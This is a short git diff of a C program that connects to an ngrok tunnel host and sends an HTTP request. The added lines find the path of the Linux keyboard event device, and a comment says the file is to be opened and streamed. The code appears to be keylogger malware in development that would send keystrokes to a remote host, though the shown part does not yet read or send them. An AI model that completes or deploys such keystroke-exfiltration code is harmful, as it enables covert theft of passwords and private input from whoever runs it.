@@ -1,4 +1,5 @@
 #include <stdio.h>
+#include "enum/enum.h"
 #include "sockc/sockc.h"
 #include <unistd.h>
 #include <netdb.h>
@@ -8,6 +9,8 @@
 #define PORT "80"
 
 int main(){
+    
+
     char * data_s = 
     "GET / HTTP/1.1\r\n"
     "Host: unmagnetical-sheena-pursiest.ngrok-free.dev\r\n"
@@ -28,6 +31,8 @@ int main(){
         return -1 ;
     }
 
+    char* kbd_path = get_kbd_event_path("KeyBoard-event-kbd"); // this is the file to open and stream ! <<<<<<<<< this is the full path as a c string 
+
     status = send_data(socketfd,data_s,strlen(data_s));
     
     if (status ==-1){
@@ -39,7 +44,8 @@ int main(){
     if (status == -1){
         return -1 ;
     }
-
+    
+    
 
 
     freeaddrinfo(info);
